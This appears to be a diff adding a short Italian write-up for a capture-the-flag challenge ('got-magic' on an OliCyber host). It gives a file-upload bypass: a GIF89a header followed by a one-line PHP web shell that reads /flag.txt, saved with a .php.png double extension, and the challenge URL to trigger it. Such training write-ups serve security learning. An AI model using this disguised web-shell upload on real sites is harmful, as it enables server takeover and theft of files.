@@ -1,0 +1,12 @@
+devo creare un file che inizialmente sia di testo, e scriverci dentro questo:
+
+
+GIF89a
+<?php system("cat /flag.txt"); ?>
+
+poi devo cambiare il nome in nome.php.png
+succesivamente devo incollare questo link sulla barra di ricerca "http://got-magic.challs.olicyber.it/uploads/1760025093shell.php.png/flag.txt"
+
+modificare da la parte "uploads/1760025093shell.php.png" con il posto dove viene salvata, che apparirà in alto a sinistra una volta caricato il file.
+
+
